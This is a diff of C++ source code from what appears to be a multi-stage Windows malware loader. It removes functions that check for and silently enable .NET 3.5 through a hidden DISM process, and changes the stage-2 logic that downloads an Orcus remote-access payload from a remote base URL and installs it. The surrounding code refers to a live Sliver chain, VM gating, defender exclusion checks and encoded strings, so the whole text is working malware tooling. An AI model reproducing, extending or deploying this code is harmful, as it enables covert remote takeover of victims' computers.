@@ -102,60 +102,6 @@ bool WriteWow64File(const WCHAR* name, const std::vector<BYTE>& data) {
     return WriteFileAtomic(target, data);
 }
 
-// The Orcus client targets .NET Framework 3.5 (CLR 2.0). Windows 10/11
-// ship 4.x and 3.5 is an optional feature - without it the client dies on
-// start with a visible .NET error dialog. Skip the drop entirely then.
-bool DotNet35Enabled() {
-    WCHAR keyPath[MAX_PATH_LEN] = {0};
-    WCHAR valueName[32] = {0};
-    StreamDecodeWide(kNet35Key, sizeof(kNet35Key), keyPath, MAX_PATH_LEN);
-    StreamDecodeWide(kNet35Install, sizeof(kNet35Install), valueName, 32);
-    if (!keyPath[0] || !valueName[0]) return false;
-
-    HKEY key = NULL;
-    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, keyPath, 0, KEY_READ, &key) != ERROR_SUCCESS) {
-        return false;
-    }
-    DWORD install = 0;
-    DWORD size = sizeof(install);
-    DWORD type = 0;
-    LSTATUS status = RegQueryValueExW(key, valueName, NULL, &type,
-                                      reinterpret_cast<BYTE*>(&install), &size);
-    RegCloseKey(key);
-    return status == ERROR_SUCCESS && type == REG_DWORD &&
-           size == sizeof(install) && install == 1;
-}
-
-// Enables the .NET 3.5 feature through DISM when it is missing - Windows
-// 10/11 can pull it from Windows Update and the CLR loads without a reboot.
-// Hidden console, bounded wait: a slow or offline box just skips the drop.
-bool EnableDotNet35() {
-    if (DotNet35Enabled()) return true;
-
-    WCHAR systemDir[MAX_PATH_LEN] = {0};
-    WCHAR dismPath[MAX_PATH_LEN] = {0};
-    WCHAR args[256] = {0};
-    if (!GetSystemDirectoryW(systemDir, MAX_PATH_LEN)) return false;
-    if (swprintf_s(dismPath, MAX_PATH_LEN, L"%s\\dism.exe", systemDir) <= 0) return false;
-    StreamDecodeWide(kNetFx3Args, sizeof(kNetFx3Args), args, 256);
-    if (!args[0]) return false;
-
-    std::wstring commandLine = L"\"" + std::wstring(dismPath) + L"\" " + std::wstring(args);
-    STARTUPINFOW startup = {};
-    startup.cb = sizeof(startup);
-    startup.dwFlags = STARTF_USESHOWWINDOW;
-    startup.wShowWindow = SW_HIDE;
-    PROCESS_INFORMATION process = {};
-    if (!CreateProcessW(NULL, &commandLine[0], NULL, NULL, FALSE,
-                        CREATE_NO_WINDOW, NULL, NULL, &startup, &process)) {
-        return false;
-    }
-    DWORD result = WaitForSingleObject(process.hProcess, 180000);
-    SafeCloseHandle(process.hThread);
-    SafeCloseHandle(process.hProcess);
-    return result == WAIT_OBJECT_0 && DotNet35Enabled();
-}
-
 // Side checks stage 2 runs itself after launching as a child process:
 // VM gate + exclusion re-verification. Fail closed — no gate, no install.
 static void Stage1EntrySideChecks(StageContext* ctx) {
@@ -313,7 +259,7 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     // register its logon task. Best-effort by design - the sliver chain is
     // already live at this point, so a missing or bad artifact never rolls
     // anything back.
-    if (ctx->orcusPath[0] && EnableDotNet35()) {
+    if (ctx->orcusPath[0]) {
         std::vector<BYTE> orcusBuf;
         if (PullArtifact(ctx->baseUrl, ctx->orcusPath, ctx->pullKey,
                          orcusBuf, RBH_MAX_ORCUS_BYTES) &&
